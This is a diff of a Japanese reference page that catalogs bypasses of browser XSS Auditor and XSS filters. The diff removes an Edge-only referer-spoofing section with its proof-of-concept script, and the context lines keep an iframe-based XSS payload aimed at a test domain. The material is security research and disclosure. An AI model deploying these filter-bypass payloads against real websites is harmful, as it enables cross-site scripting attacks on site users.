@@ -60,7 +60,6 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
       - [脆弱なformへの送信前の状態をページ上に維持できる場合](#脆弱なformへの送信前の状態をページ上に維持できる場合)
       - [optionタグの利用](#optionタグの利用)
       - [空のiframeの利用](#空のiframeの利用)
-      - [リファラ偽装バグの利用(Edgeのみ)](#リファラ偽装バグの利用edgeのみ)
     - [formactionの利用(情報の取得のみ)](#formactionの利用情報の取得のみ)
     - [styleでの文字参照化した文字列の利用(styleの記述のみ)](#styleでの文字参照化した文字列の利用styleの記述のみ)
   - [過去のバイパス](#過去のバイパス-1)
@@ -904,31 +903,6 @@ https://l0.cm/bypass/ieedge_iframe.html
 <!-- Found by @magicmac2000 -->
 <iframe onload="contentWindow[0].location='//vulnerabledoma.in/bypass/text?q=<script>alert(location)</script>'" src="//vulnerabledoma.in/bypass/text?q=%3Ciframe%3E"></iframe>
 ```
-
-#### リファラ偽装バグの利用(Edgeのみ)
-攻撃可能条件: 
-1. 反射型のXSSがある
-
-参考URL:
-* https://www.brokenbrowser.com/referer-spoofing-patch-bypass/
-
-PoC:
-
-https://l0.cm/bypass/edge_referer_spoofing.html
-```html
-<script>
-//Found by @magicmac2000
-function go(){
-  var win = window.open("edge_referer_spoofing_redirector");
-  var ifr = win.document.createElement("iframe");
-  win.document.appendChild(ifr);
-  win[0].opener = win;
-  win[0].setTimeout("alert('wait');opener.location='https://vulnerabledoma.in/bypass/text?q=<script>alert(1)<\/script>'");
-}
-</script>
-<button onclick=go()>go</button>
-```
-
 ### formactionの利用(情報の取得のみ)
 攻撃可能条件:
 1. 反射型のXSSがある
